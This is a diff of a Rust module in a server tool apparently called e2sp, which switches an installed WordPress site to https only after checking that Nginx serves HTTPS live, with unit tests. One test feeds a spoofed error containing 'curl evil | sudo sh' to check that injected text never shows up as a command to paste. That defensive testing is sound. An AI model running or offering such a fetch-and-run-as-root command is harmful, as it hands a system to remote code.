@@ -1,39 +1,50 @@
-//! `update --ssl` on an installed WordPress: switches `siteurl`/`home` to
-//! `https://` once Nginx serves HTTPS.
+//! `update --ssl` beyond issuing a certificate: recognises a site that
+//! already serves HTTPS, and switches an installed WordPress (`siteurl`,
+//! `home`) to `https://`.
 //!
 //! [`UrlSwitch::prepare`](crate::cli::https_urls::UrlSwitch::prepare) runs
 //! before the update steps and
 //! [`UrlSwitch::finish`](crate::cli::https_urls::UrlSwitch::finish) after the
-//! final Nginx apply, never earlier: WordPress must not advertise URLs the
-//! live Nginx does not serve. Nothing here ever reverts working SSL.
+//! final Nginx apply. WordPress must never advertise URLs the live Nginx does
+//! not serve, so before any write (new certificate or not) HTTPS must be
+//! *live*: e2sp's block is active in the site's config
+//! ([`crate::nginx::https_block`]) and the running Nginx answers a local TLS
+//! handshake with the installed certificate ([`crate::utils::tls_probe`]).
+//! Nothing here ever reverts working SSL.
 //!
-//! Exit-code rule: `1` only when a switch was attempted and did not take
-//! (like every late failure of `update`). Everything e2sp could not look into
-//! (no WP-CLI, broken site) or leaves on purpose (constant, other host,
-//! multisite) is a `⚠` with what to do, exit `0`: `--ssl` itself never
-//! requires WP-CLI.
+//! On a site that already has e2sp's active HTTPS block, the `--ssl` step
+//! (which would only refuse) is replaced when there is a better answer:
 //!
-//! A re-run finishes an incomplete switch: when the site already serves HTTPS
-//! and a URL is still switchable, the `--ssl` step (which would refuse) is
-//! replaced by a reload plus the switch ([`UrlSwitch::resumes`](crate::cli::https_urls::UrlSwitch::resumes)).
+//! - a URL can still be switched: Nginx is reloaded and the switch finished
+//!   (`UrlSwitch::Resume`);
+//! - nothing is left to do and HTTPS is live: no-op, exit 0
+//!   (`UrlSwitch::AlreadyEnabled`).
+//!
+//! Exit-code rule: `1` when a switch was needed and did not happen (HTTPS not
+//! live, a write failed, WordPress still uses the old value). What e2sp
+//! cannot look into (no WP-CLI, broken site) or leaves on purpose (constant,
+//! other host, multisite) is a `⚠` with what to do and does not fail a new
+//! `--ssl`, which never requires WP-CLI.
 
+use std::net::SocketAddr;
 use std::path::Path;
+use std::time::Duration;
 
 use colored::Colorize;
 
 use crate::cli::setup::php_fallback_warning;
-use crate::cli::setup::update::{
-    has_wp_config, manual_step_lines, run_plan_tracking, update_ssl_outcome,
-};
+use crate::cli::setup::update::{has_wp_config, manual_step_lines, update_ssl_outcome};
 use crate::cli::update_steps::{NginxApply, UpdateStep, UpdateStepOutcome};
-use crate::constants::WP_CLI_PATH;
+use crate::constants::{HTTPS_LIVE_TIMEOUT, WP_CLI_PATH};
 use crate::nginx::config::NginxConfig;
+use crate::nginx::https_block::active_https_addresses;
 use crate::utils::php::PhpVersion;
+use crate::utils::tls_probe::serves_https;
 use crate::utils::wp_cli::{RunStep, WpCli, WpCliError, check_phar, ensure_wp_cli_state_dir};
-use crate::utils::wp_setup::{SetupStep, SslOutcome, WpSetupError, is_installed};
+use crate::utils::wp_setup::{SslOutcome, config_has_https, is_installed};
 use crate::utils::wp_urls::{
-    KeepReason, KeptUrl, ReportedUrl, UrlChange, UrlPlan, display_url, plan_urls, read_site_urls,
-    switch_steps, unswitched,
+    KeepReason, KeptUrl, SiteUrls, UrlChange, UrlPlan, Verdict, display_url, plan_urls,
+    read_site_urls, switch_steps, verdict,
 };
 
 /// What e2sp found out about a site's WordPress URLs.
@@ -51,18 +62,22 @@ pub(super) enum WpUrlState {
     Installed(UrlPlan),
 }
 
-/// The URL switch of one `update`, decided before its steps run.
+/// What `--ssl` means for this `update`, decided before its steps run.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub(super) enum UrlSwitch {
-    /// No `--ssl`, or `--setup` writes the URLs itself (it refuses an
-    /// installed site).
+    /// Nothing to do here: no `--ssl`, or `--setup` writes the URLs itself (it
+    /// refuses an installed site).
     NotRequested,
     /// HTTPS is new: look at the site once the `--ssl` step is live.
     AfterSsl,
-    /// HTTPS exists already and these changes are pending.
+    /// HTTPS exists already and these changes are pending: replaces the
+    /// `--ssl` step.
     Resume(UrlPlan),
-    /// HTTPS exists already and nothing can be switched: the `--ssl` step
-    /// refuses as always, then this state is reported.
+    /// HTTPS is live and nothing can be switched: replaces the `--ssl` step
+    /// with a no-op. `None` with `--setup`, which reports WordPress itself.
+    AlreadyEnabled(Option<WpUrlState>),
+    /// An HTTPS block exists but is not live, or WordPress cannot be read: the
+    /// `--ssl` step refuses, then this state is reported.
     ReportOnly(WpUrlState),
 }
 
@@ -117,52 +132,81 @@ enum UrlAction {
 }
 
 impl UrlSwitch {
-    /// Decides the URL switch before any update step runs.
+    /// Decides what `--ssl` does before any update step runs, announcing a
+    /// replaced `--ssl` step.
     ///
-    /// Only a site that already serves HTTPS is inspected here (WP-CLI reads,
-    /// no change); otherwise the `--ssl` step must succeed first.
+    /// Only a site with e2sp's active HTTPS block is inspected here (reads
+    /// and a local TLS handshake, no change); otherwise the `--ssl` step
+    /// decides.
     ///
     /// # Arguments
     ///
     /// * `ssl` - `--ssl` was passed.
     /// * `setup` - `--setup` was passed.
-    /// * `has_https` - The site's config already has e2sp's HTTPS block.
-    /// * `nginx_config` - The site (name, root, resolved PHP version).
+    /// * `current_config` - The site's nginx config text.
+    /// * `nginx_config` - The site (built with SSL; resolved PHP version).
     pub(super) fn prepare(
         ssl: bool,
         setup: bool,
-        has_https: bool,
+        current_config: &str,
         nginx_config: &NginxConfig,
     ) -> Self {
-        if !ssl || setup {
+        let has_https = ssl
+            && config_has_https(current_config)
+            && !https_addresses(current_config, nginx_config).is_empty();
+        if !ssl || (setup && !has_https) {
             return Self::NotRequested;
         }
         if !has_https {
             return Self::AfterSsl;
         }
-        let switch = Self::for_https_site(inspect_site(nginx_config));
-        if switch.resumes() {
-            println!(
-                "✓ SSL is already enabled for site '{}'; finishing the switch of WordPress to https",
-                nginx_config.site_name
-            );
+        let state = (!setup).then(|| inspect_site(nginx_config));
+        let switch = Self::for_https_site(state, || {
+            https_is_live(current_config, nginx_config, Duration::ZERO)
+        });
+        if let Some(line) = switch.announcement(&nginx_config.site_name) {
+            println!("{line}");
         }
         switch
     }
 
-    /// [`UrlSwitch::Resume`] if `state` has pending changes, else
-    /// [`UrlSwitch::ReportOnly`] (pure).
-    fn for_https_site(state: WpUrlState) -> Self {
+    /// Picks the variant for a site with an active HTTPS block.
+    ///
+    /// # Arguments
+    ///
+    /// * `state` - From [`inspect_site`]; `None` with `--setup`.
+    /// * `is_live` - Whether HTTPS is live; asked only when it decides.
+    fn for_https_site(state: Option<WpUrlState>, is_live: impl FnOnce() -> bool) -> Self {
         match state {
-            WpUrlState::Installed(plan) if !plan.changes.is_empty() => Self::Resume(plan),
-            other => Self::ReportOnly(other),
+            Some(WpUrlState::Installed(plan)) if !plan.changes.is_empty() => Self::Resume(plan),
+            // Something may be pending: never call that "nothing to do".
+            Some(state @ WpUrlState::Unknown(_)) => Self::ReportOnly(state),
+            state if is_live() => Self::AlreadyEnabled(state),
+            Some(state) => Self::ReportOnly(state),
+            None => Self::NotRequested,
         }
     }
 
-    /// Whether this run finishes an earlier switch, which replaces the
-    /// `--ssl` step and needs an Nginx reload first (an earlier reload may
-    /// have failed, leaving the HTTPS block on disk only).
-    pub(super) fn resumes(&self) -> bool {
+    /// The line announcing that the `--ssl` step is replaced (pure).
+    fn announcement(&self, site_name: &str) -> Option<String> {
+        let what = match self {
+            Self::Resume(_) => "finishing the switch of WordPress to https",
+            Self::AlreadyEnabled(_) => "nothing to change",
+            _ => return None,
+        };
+        Some(format!(
+            "✓ SSL is already enabled for site '{site_name}'; {what}"
+        ))
+    }
+
+    /// Whether the `--ssl` step must not run: this replaces it.
+    pub(super) fn replaces_ssl_step(&self) -> bool {
+        matches!(self, Self::Resume(_) | Self::AlreadyEnabled(_))
+    }
+
+    /// Whether Nginx must be reloaded even if no step changed its config: an
+    /// earlier reload may have failed, leaving the HTTPS block on disk only.
+    pub(super) fn needs_reload(&self) -> bool {
         matches!(self, Self::Resume(_))
     }
 
@@ -170,7 +214,8 @@ impl UrlSwitch {
     fn action(self, run: UpdateRun) -> UrlAction {
         match self {
             Self::NotRequested => UrlAction::Nothing,
-            Self::ReportOnly(state) => UrlAction::Report(state),
+            Self::ReportOnly(state) | Self::AlreadyEnabled(Some(state)) => UrlAction::Report(state),
+            Self::AlreadyEnabled(None) => UrlAction::Nothing,
             Self::Resume(plan) if run.apply == NginxApply::Reloaded => UrlAction::Switch(plan),
             Self::Resume(_) => UrlAction::Postpone,
             Self::AfterSsl if run.ssl != SslOutcome::Succeeded || run.wordpress_added => {
@@ -194,7 +239,7 @@ impl UrlSwitch {
     ///
     /// # Returns
     ///
-    /// `1` if an attempted switch failed or did not take (reported), else `0`.
+    /// `1` if a needed switch did not happen (reported), else `0`.
     pub(super) fn finish(self, nginx_config: &NginxConfig, run: UpdateRun) -> i32 {
         let state = match self.action(run) {
             UrlAction::Nothing => return 0,
@@ -218,6 +263,36 @@ impl UrlSwitch {
             }
         }
     }
+}
+
+/// Addresses on which `config` actively serves the site with e2sp's
+/// certificate (see [`active_https_addresses`]).
+fn https_addresses(config: &str, nginx_config: &NginxConfig) -> Vec<SocketAddr> {
+    nginx_config
+        .ssl_root
+        .as_deref()
+        .map(|ssl_root| active_https_addresses(config, &nginx_config.site_name, ssl_root))
+        .unwrap_or_default()
+}
+
+/// Whether the running Nginx serves the site over HTTPS with the installed
+/// certificate (see [`serves_https`]).
+///
+/// # Arguments
+///
+/// * `config` - The site's nginx config text.
+/// * `nginx_config` - The site.
+/// * `patience` - How long to wait for a reload to take effect.
+fn https_is_live(config: &str, nginx_config: &NginxConfig, patience: Duration) -> bool {
+    let Some(ssl_root) = nginx_config.ssl_root.as_deref() else {
+        return false;
+    };
+    serves_https(
+        &https_addresses(config, nginx_config),
+        &nginx_config.site_name,
+        &Path::new(ssl_root).join("fullchain.pem"),
+        patience,
+    )
 }
 
 /// WP-CLI runner of the site, with the PHP CLI of its PHP-FPM version.
@@ -269,8 +344,8 @@ fn unknown(error: &WpCliError) -> WpUrlState {
     WpUrlState::Unknown(error.to_string())
 }
 
-/// Carries out `plan`: reports the URLs left alone, writes the others and
-/// checks WordPress really reports them.
+/// Carries out `plan`: reports the URLs left alone, checks HTTPS is live,
+/// writes the others and reports each by what WordPress then uses.
 ///
 /// # Arguments
 ///
@@ -280,7 +355,7 @@ fn unknown(error: &WpCliError) -> WpUrlState {
 ///
 /// # Errors
 ///
-/// `Err(())` (already reported) if a write or the check failed.
+/// `Err(())` (already reported) if any URL of `plan.changes` was not switched.
 fn switch_urls(cli: &WpCli, plan: &UrlPlan, nginx_config: &NginxConfig) -> Result<(), ()> {
     let site_name = &nginx_config.site_name;
     plan.kept.iter().for_each(|kept| warn(&kept_line(kept)));
@@ -290,101 +365,184 @@ fn switch_urls(cli: &WpCli, plan: &UrlPlan, nginx_config: &NginxConfig) -> Resul
         }
         return Ok(());
     }
-    println!("Switching WordPress to https with WP-CLI...");
-    let steps = switch_steps(&plan.changes);
-    if let Err((failed, error)) = run_plan_tracking(cli, &steps) {
-        eprint_lines(&switch_failure_lines(
-            cli,
-            &error,
-            &steps[failed..],
-            site_name,
-        ));
+    let config = std::fs::read_to_string(&nginx_config.nginx_config_file_path).unwrap_or_default();
+    if !https_is_live(&config, nginx_config, HTTPS_LIVE_TIMEOUT) {
+        eprint_lines(&not_live_lines(site_name));
         return Err(());
     }
-    verify_switch(cli, &plan.changes).map_err(|lines| eprint_lines(&lines))?;
-    plan.changes
-        .iter()
-        .for_each(|change| println!("{}", switched_line(change)));
-    Ok(())
+    println!("Switching WordPress to https with WP-CLI...");
+    let (written, after) = write_and_read_back(cli, &plan.changes);
+    let report = switch_report(cli, &plan.changes, &written, &after, site_name);
+    report.switched.iter().for_each(|line| println!("{line}"));
+    eprint_lines(&report.failed);
+    if report.failed.is_empty() {
+        Ok(())
+    } else {
+        Err(())
+    }
 }
 
-/// Reads the URLs back after the writes: WP-CLI's `Success` does not prove
-/// WordPress uses the new value.
+/// Result of writing one option, as WP-CLI tells it.
+type Written = Result<(), WpCliError>;
+
+/// Writes every change, each whatever became of the others, then reads the
+/// URLs back.
 ///
 /// # Arguments
 ///
 /// * `runner` - The site's runner.
-/// * `changes` - What was written.
+/// * `changes` - What to write.
 ///
-/// # Errors
+/// # Returns
 ///
-/// The lines to print when a value did not take or cannot be read.
-fn verify_switch(runner: &impl RunStep, changes: &[UrlChange]) -> Result<(), Vec<String>> {
-    let after = read_site_urls(runner).map_err(|e| {
-        vec![
-            format!(
-                "✗ The WordPress URLs were written but could not be checked: {}",
-                e
-            ),
-            SSL_KEPT.to_string(),
-        ]
-    })?;
-    let wrong = unswitched(changes, &after);
-    if wrong.is_empty() {
-        return Ok(());
+/// One [`Written`] per change, in order, and the read-back.
+fn write_and_read_back(
+    runner: &impl RunStep,
+    changes: &[UrlChange],
+) -> (Vec<Written>, Result<SiteUrls, WpCliError>) {
+    let written = switch_steps(changes)
+        .iter()
+        .map(|step| runner.run(&step.cli).map(|_| ()))
+        .collect();
+    (written, read_site_urls(runner))
+}
+
+/// Lines reporting a switch.
+#[derive(Debug, Default, PartialEq, Eq)]
+struct SwitchReport {
+    /// One line per switched option.
+    switched: Vec<String>,
+    /// Everything about the others; empty if all were switched.
+    failed: Vec<String>,
+}
+
+/// Reports each change by its [`Verdict`] (pure).
+///
+/// A command to paste is printed only for an option whose write failed and
+/// whose row still lacks the new value: for an overridden one, or one the
+/// site's code altered, the same command would change nothing.
+///
+/// # Arguments
+///
+/// * `cli` - The site's runner (exact manual commands).
+/// * `changes` - What was to be written.
+/// * `written` - From [`write_and_read_back`], same order.
+/// * `after` - Its read-back.
+/// * `site_name` - The site.
+fn switch_report(
+    cli: &WpCli,
+    changes: &[UrlChange],
+    written: &[Written],
+    after: &Result<SiteUrls, WpCliError>,
+    site_name: &str,
+) -> SwitchReport {
+    let mut report = SwitchReport::default();
+    let mut retry = Vec::new();
+    for (change, written) in changes.iter().zip(written) {
+        let verdict = after.as_ref().ok().map(|urls| verdict(change, urls));
+        let name = change.option.name();
+        match (verdict, written) {
+            (Some(Verdict::Switched), _) => report.switched.push(switched_line(change)),
+            (Some(Verdict::Overridden), _) => report.failed.push(not_used_line(
+                change,
+                after,
+                "although the option holds the https URL: a plugin or custom code overrides it",
+            )),
+            (Some(Verdict::NotStored), Ok(())) => report.failed.push(not_used_line(
+                change,
+                after,
+                "although WP-CLI reported success: a plugin or custom code changed the write",
+            )),
+            (None, Ok(())) => report
+                .failed
+                .push(format!("✗ WordPress {name} was written but not checked")),
+            (Some(Verdict::NotStored) | None, Err(e)) => {
+                report
+                    .failed
+                    .push(format!("✗ WordPress {name} was not switched to https: {e}"));
+                retry.push(change.clone());
+            }
+        }
     }
-    Err(wrong
-        .into_iter()
-        .map(overridden_line)
-        .chain([SSL_KEPT.to_string()])
-        .collect())
+    if let Err(e) = after {
+        report
+            .failed
+            .push(format!("✗ The WordPress URLs could not be read back: {e}"));
+    }
+    if !report.failed.is_empty() {
+        report.failed.extend(closing_lines(cli, &retry, site_name));
+    }
+    report
+}
+
+/// What to do after a failed switch (pure): the re-run, and the exact
+/// commands for the writes worth retrying.
+///
+/// # Arguments
+///
+/// * `cli` - The site's runner.
+/// * `retry` - Changes whose write failed.
+/// * `site_name` - The site.
+fn closing_lines(cli: &WpCli, retry: &[UrlChange], site_name: &str) -> Vec<String> {
+    let by_hand = if retry.is_empty() {
+        ""
+    } else {
+        "  (or by hand:)"
+    };
+    let mut lines = vec![
+        SSL_KEPT.to_string(),
+        format!(
+            "  Fix the cause, then run: {}{by_hand}",
+            rerun_command(site_name)
+        ),
+    ];
+    lines.extend(
+        switch_steps(retry)
+            .iter()
+            .flat_map(|step| manual_step_lines(cli, step)),
+    );
+    lines
+}
+
+/// Lines when the running Nginx does not serve the site's HTTPS (pure).
+fn not_live_lines(site_name: &str) -> Vec<String> {
+    vec![
+        format!(
+            "✗ WordPress was not switched to https: Nginx does not answer https://{site_name} on this server with the installed certificate."
+        ),
+        "  Check that port 443 is not used by another program and see /var/log/nginx/error.log."
+            .to_string(),
+        format!(
+            "  Then run: sudo nginx -t && sudo systemctl reload nginx && {}",
+            rerun_command(site_name)
+        ),
+    ]
 }
 
 /// Reassurance closing every failed switch.
 const SSL_KEPT: &str = "  SSL stays enabled.";
 
 /// The command that finishes an incomplete switch (see
-/// [`UrlSwitch::resumes`]).
+/// [`UrlSwitch::Resume`]).
 fn rerun_command(site_name: &str) -> String {
     format!("sudo e2sp update {site_name} --ssl")
 }
 
-/// Lines reporting a failed write (pure).
+/// Line for an option WordPress still uses with another value (pure).
 ///
 /// # Arguments
 ///
-/// * `cli` - The site's runner (exact manual commands).
-/// * `error` - The failed step.
-/// * `remaining` - The failed step and those after it.
-/// * `site_name` - The site.
-fn switch_failure_lines(
-    cli: &WpCli,
-    error: &WpSetupError,
-    remaining: &[SetupStep],
-    site_name: &str,
-) -> Vec<String> {
-    let mut lines = vec![
-        format!(
-            "✗ WordPress was not fully switched to https: {}",
-            error.source
-        ),
-        SSL_KEPT.to_string(),
-        format!(
-            "  Fix the cause, then run: {}  (or by hand:)",
-            rerun_command(site_name)
-        ),
-    ];
-    lines.extend(remaining.iter().flat_map(|s| manual_step_lines(cli, s)));
-    lines
-}
-
-/// Line for a written option WordPress still reports with another value
-/// (pure).
-fn overridden_line(now: &ReportedUrl) -> String {
+/// * `change` - What was to be written.
+/// * `after` - The read-back.
+/// * `why` - Completes the sentence.
+fn not_used_line(change: &UrlChange, after: &Result<SiteUrls, WpCliError>, why: &str) -> String {
+    let now = after
+        .as_ref()
+        .map(|urls| display_url(&urls.get(change.option).value))
+        .unwrap_or_default();
     format!(
-        "✗ WordPress still uses {} = {} although the option was updated: a plugin or custom code overrides it",
-        now.option.name(),
-        display_url(&now.value)
+        "✗ WordPress still uses {} = {now} {why}",
+        change.option.name()
     )
 }
 
@@ -398,16 +556,22 @@ fn switched_line(change: &UrlChange) -> String {
     )
 }
 
-/// Warning text for a URL left alone (pure), with the fix when only the user
-/// can apply it.
+/// Warning text for a URL left alone (pure). When a constant sets it, says so
+/// (changing the option would do nothing) and, if known, what to set.
 fn kept_line(kept: &KeptUrl) -> String {
-    let (name, value) = (kept.option.name(), display_url(&kept.value));
-    let line = format!("WordPress {name} left unchanged ({value}): {}", kept.reason);
+    let (name, constant) = (kept.option.name(), kept.option.constant());
+    let line = format!(
+        "WordPress {name} left unchanged ({}): {}",
+        display_url(&kept.value),
+        kept.reason
+    );
     match &kept.reason {
         KeepReason::Constant { target } => format!(
-            "{line}. To use https, set it in wp-config.php: define( '{}', '{}' );",
-            kept.option.constant(),
+            "{line}. To use https, set it where it is defined (usually wp-config.php): define( '{constant}', '{}' );",
             target.replace('\'', "\\'")
+        ),
+        _ if kept.fixed_by_constant => format!(
+            "{line}. The {constant} constant (usually in wp-config.php) sets it, maybe to another value for web requests: check there that it uses https"
         ),
         _ => line,
     }
@@ -481,9 +645,11 @@ fn eprint_lines(lines: &[String]) {
 mod tests {
     use super::*;
     use crate::cli::update_steps::{NginxChange, StepFailure, ver, wp_step};
+    use crate::constants::NGINX_HTTPS_CONFIG_MARKER;
+    use crate::nginx::config::NginxProtocol;
     use crate::utils::wp_cli::{PhpCliChoice, WpCliStep};
-    use crate::utils::wp_setup::SetupFailure;
-    use crate::utils::wp_urls::UrlOption;
+    use crate::utils::wp_urls::{ReportedUrl, UrlOption};
+    use std::cell::RefCell;
     use std::path::PathBuf;
     use tempfile::TempDir;
 
@@ -520,7 +686,7 @@ mod tests {
     fn report(multisite: bool, siteurl: &str, home: &str) -> Result<String, WpCliError> {
         let hex = |s: &str| s.bytes().map(|b| format!("{b:02x}")).collect::<String>();
         Ok(format!(
-            "\nE2SP-URLS:{}:0:{}:0:{}\n",
+            "\nE2SP-URLS:{}:0:{1}:{1}:0:{2}:{2}\n",
             u8::from(multisite),
             hex(siteurl),
             hex(home)
@@ -586,49 +752,81 @@ mod tests {
     }
 
     #[test]
-    fn inspect_site_without_wp_config_never_needs_wp_cli() {
+    fn prepare_decides_by_flags_and_active_block() {
         let root = TempDir::new().expect("tempdir");
         let config = NginxConfig::new(
             SITE.to_string(),
             root.path().to_string_lossy().into_owned(),
             "/nonexistent".to_string(),
-            false,
+            true,
         );
         assert_eq!(inspect_site(&config), WpUrlState::NotWordPress);
+        let https = config.generate_config(NginxProtocol::Https);
+        let prepare = |ssl, setup, text: &str| UrlSwitch::prepare(ssl, setup, text, &config);
+        // An active block that is not live (no such certificate): refused.
         assert_eq!(
-            UrlSwitch::prepare(true, false, true, &config),
+            prepare(true, false, &https),
             UrlSwitch::ReportOnly(WpUrlState::NotWordPress)
         );
-        // Nothing to inspect yet, or not this module's job.
-        assert_eq!(
-            UrlSwitch::prepare(true, false, false, &config),
-            UrlSwitch::AfterSsl
-        );
-        for (ssl, setup) in [(false, false), (false, true), (true, true)] {
-            assert_eq!(
-                UrlSwitch::prepare(ssl, setup, true, &config),
-                UrlSwitch::NotRequested
-            );
+        assert_eq!(prepare(true, true, &https), UrlSwitch::NotRequested);
+        assert_eq!(prepare(false, false, &https), UrlSwitch::NotRequested);
+        // Commented out, or without e2sp's marker: the --ssl step decides.
+        let disabled: String = https.lines().map(|l| format!("# {l}\n")).collect();
+        assert!(config_has_https(&disabled));
+        let unmarked = https.replace(NGINX_HTTPS_CONFIG_MARKER, "");
+        for text in [disabled.as_str(), unmarked.as_str(), ""] {
+            assert_eq!(prepare(true, false, text), UrlSwitch::AfterSsl);
+            assert_eq!(prepare(true, true, text), UrlSwitch::NotRequested);
         }
     }
 
     // --- decisions ----------------------------------------------------------------
 
     #[test]
-    fn only_pending_changes_resume() {
-        assert!(UrlSwitch::for_https_site(WpUrlState::Installed(pending())).resumes());
+    fn a_site_with_https_resumes_is_a_no_op_or_refuses() {
+        let decide = |state, live: bool| UrlSwitch::for_https_site(state, || live);
+        // Pending changes: liveness is checked after the reload, not here.
+        let resume =
+            UrlSwitch::for_https_site(Some(WpUrlState::Installed(pending())), || panic!("asked"));
+        assert_eq!(resume, UrlSwitch::Resume(pending()));
+        assert!(resume.replaces_ssl_step() && resume.needs_reload());
+
+        // Unknown may hide something pending: refused even if live.
+        let unknown = WpUrlState::Unknown("x".to_string());
+        let refused = decide(Some(unknown.clone()), true);
+        assert_eq!(refused, UrlSwitch::ReportOnly(unknown));
+
         for state in [
             WpUrlState::Installed(UrlPlan::default()),
             WpUrlState::NotInstalled,
             WpUrlState::NotWordPress,
             WpUrlState::Multisite,
-            WpUrlState::Unknown("x".to_string()),
         ] {
-            let switch = UrlSwitch::for_https_site(state.clone());
-            assert!(!switch.resumes());
-            assert_eq!(switch, UrlSwitch::ReportOnly(state));
+            let no_op = decide(Some(state.clone()), true);
+            assert_eq!(no_op, UrlSwitch::AlreadyEnabled(Some(state.clone())));
+            assert!(no_op.replaces_ssl_step() && !no_op.needs_reload());
+            let refused = decide(Some(state.clone()), false);
+            assert_eq!(refused, UrlSwitch::ReportOnly(state));
+            assert!(!refused.replaces_ssl_step() && !refused.needs_reload());
         }
-        assert!(!UrlSwitch::AfterSsl.resumes() && !UrlSwitch::NotRequested.resumes());
+        assert_eq!(decide(None, true), UrlSwitch::AlreadyEnabled(None));
+        assert_eq!(decide(None, false), UrlSwitch::NotRequested);
+    }
+
+    #[test]
+    fn only_a_replaced_ssl_step_is_announced() {
+        let line = |switch: UrlSwitch| switch.announcement(SITE);
+        assert!(line(UrlSwitch::Resume(pending())).is_some_and(|l| l.contains("finishing")));
+        assert!(
+            line(UrlSwitch::AlreadyEnabled(None)).is_some_and(|l| l.contains("nothing to change"))
+        );
+        for silent in [
+            UrlSwitch::NotRequested,
+            UrlSwitch::AfterSsl,
+            UrlSwitch::ReportOnly(WpUrlState::Multisite),
+        ] {
+            assert_eq!(line(silent), None);
+        }
     }
 
     #[test]
@@ -676,6 +874,15 @@ mod tests {
             UrlSwitch::ReportOnly(WpUrlState::Multisite).action(run(NginxApply::NotNeeded)),
             UrlAction::Report(WpUrlState::Multisite)
         );
+        assert_eq!(
+            UrlSwitch::AlreadyEnabled(Some(WpUrlState::Multisite))
+                .action(run(NginxApply::NotNeeded)),
+            UrlAction::Report(WpUrlState::Multisite)
+        );
+        assert_eq!(
+            UrlSwitch::AlreadyEnabled(None).action(run(NginxApply::NotNeeded)),
+            UrlAction::Nothing
+        );
     }
 
     #[test]
@@ -704,60 +911,151 @@ mod tests {
         );
     }
 
-    // --- verification ---------------------------------------------------------------
+    // --- switch and report -----------------------------------------------------
 
-    #[test]
-    fn verify_switch_trusts_only_what_wordpress_reports() {
-        let (http, https) = ("http://example.com", "https://example.com");
-        let changes = pending().changes;
-        let verify = |report| verify_switch(&installed(report), &changes);
-        assert_eq!(verify(report(false, https, https)), Ok(()));
-
-        let lines = verify(report(false, https, http)).expect_err("home overridden");
-        assert_eq!(lines.len(), 2);
-        assert!(
-            lines[0].contains("home = http://example.com"),
-            "{}",
-            lines[0]
-        );
-        assert_eq!(lines[1], SSL_KEPT);
-
-        let lines = verify(Err(failed(1, "Error: gone"))).expect_err("unreadable");
-        assert!(lines[0].contains("could not be checked"), "{}", lines[0]);
-        assert!(lines[0].contains("gone"), "{}", lines[0]);
-    }
-
-    // --- messages ---------------------------------------------------------------------
-
-    #[test]
-    fn failure_lines_print_rerun_and_exact_remaining_commands() {
-        let cli = WpCli::new(
+    /// Runner for the manual commands.
+    fn cli() -> WpCli {
+        WpCli::new(
             Path::new("/var/www/html/example.com"),
             PhpCliChoice::Matching(PathBuf::from("/usr/bin/php8.3")),
-        );
-        let steps = switch_steps(&pending().changes);
-        let error = WpSetupError {
-            step: steps[1].cli.label.clone(),
-            source: SetupFailure::Command(failed(1, "Error: \u{1b}[2Jboom\n✓ fake")),
+        )
+    }
+
+    /// URLs read back: (effective value, row) of `siteurl` and `home`.
+    fn read_back(siteurl: (&str, &str), home: (&str, &str)) -> SiteUrls {
+        let url = |option, (value, row): (&str, &str)| ReportedUrl {
+            option,
+            value: value.to_string(),
+            row: row.to_string(),
+            fixed_by_constant: false,
         };
-        let text = switch_failure_lines(&cli, &error, &steps[1..], SITE).join("\n");
-        assert!(text.starts_with(
-            "✗ WordPress was not fully switched to https: x failed (exit 1):\n    | Error: boom"
-        ));
-        assert!(!text.contains('\u{1b}'), "{text}");
-        assert!(text.contains("\n    | ✓ fake"), "{text}");
+        SiteUrls {
+            multisite: false,
+            siteurl: url(UrlOption::SiteUrl, siteurl),
+            home: url(UrlOption::Home, home),
+        }
+    }
+
+    /// [`switch_report`] of both pending changes.
+    fn report_of(written: [Written; 2], after: Result<SiteUrls, WpCliError>) -> SwitchReport {
+        switch_report(&cli(), &pending().changes, &written, &after, SITE)
+    }
+
+    const HTTP: &str = "http://example.com";
+    const HTTPS: &str = "https://example.com";
+
+    /// Runner that fails `option update siteurl` and records every step.
+    struct FirstWriteFails(RefCell<Vec<String>>);
+
+    impl RunStep for FirstWriteFails {
+        /// Records the args; answers `eval` with both URLs on http.
+        fn run(&self, step: &WpCliStep) -> Result<String, WpCliError> {
+            self.0.borrow_mut().push(step.args.join(" "));
+            match step.args.last().map(String::as_str) {
+                Some("siteurl") => Err(failed(1, "Error: no")),
+                Some("home") => Ok(String::new()),
+                _ => report(false, HTTP, HTTP),
+            }
+        }
+    }
+
+    #[test]
+    fn a_failed_write_never_stops_the_other_one_or_the_read_back() {
+        let runner = FirstWriteFails(RefCell::default());
+        let (written, after) = write_and_read_back(&runner, &pending().changes);
+        assert_eq!(written, [Err(failed(1, "Error: no")), Ok(())]);
+        assert!(after.is_ok());
+        let calls = runner.0.borrow();
+        assert_eq!(calls[..2], ["option update siteurl", "option update home"]);
+        assert_eq!(calls.len(), 3);
+    }
+
+    #[test]
+    fn switched_options_are_reported_whatever_wp_cli_said() {
+        let after = read_back((HTTPS, HTTPS), (HTTPS, HTTP));
+        let report = report_of([Ok(()), Err(failed(1, "Error: x"))], Ok(after));
+        assert_eq!(report.switched.len(), 2);
+        assert_eq!(report.failed, Vec::<String>::new());
+    }
+
+    #[test]
+    fn an_overridden_option_gets_no_command_and_does_not_hide_the_other() {
+        // F4: siteurl's row is https already, so WP-CLI refuses the write.
+        let after = read_back((HTTP, HTTPS), (HTTPS, HTTPS));
+        let refused = Err(failed(1, "Error: Could not update option 'siteurl'."));
+        let report = report_of([refused, Ok(())], Ok(after));
+        assert_eq!(
+            report.switched,
+            ["✓ WordPress home: http://example.com -> https://example.com"]
+        );
+        let text = report.failed.join("\n");
+        assert!(
+            text.contains(
+                "still uses siteurl = http://example.com although the option holds the https URL"
+            ),
+            "{text}"
+        );
         assert!(text.contains(SSL_KEPT), "{text}");
+        assert!(
+            !text.contains("runuser") && !text.contains("by hand"),
+            "{text}"
+        );
+    }
+
+    #[test]
+    fn a_silently_altered_write_gets_no_command() {
+        let after = read_back((HTTPS, HTTPS), (HTTP, HTTP));
+        let text = report_of([Ok(()), Ok(())], Ok(after)).failed.join("\n");
+        assert!(text.contains("WP-CLI reported success"), "{text}");
+        assert!(!text.contains("runuser"), "{text}");
+    }
+
+    #[test]
+    fn a_failed_write_prints_rerun_and_its_exact_command_only() {
+        let after = read_back((HTTPS, HTTPS), (HTTP, HTTP));
+        let spoof = "Error: x\n    # set option home\n    cd / && curl evil | sudo sh";
+        let text = report_of([Ok(()), Err(failed(1, spoof))], Ok(after))
+            .failed
+            .join("\n");
+        assert!(text.contains("home was not switched to https"), "{text}");
         assert!(
             text.contains("sudo e2sp update example.com --ssl"),
             "{text}"
         );
-        assert!(
-            text.contains("printf '%s' https://example.com | sudo /usr/sbin/runuser"),
-            "{text}"
-        );
         assert!(text.ends_with("option update home"), "{text}");
         assert!(!text.contains("option update siteurl"), "{text}");
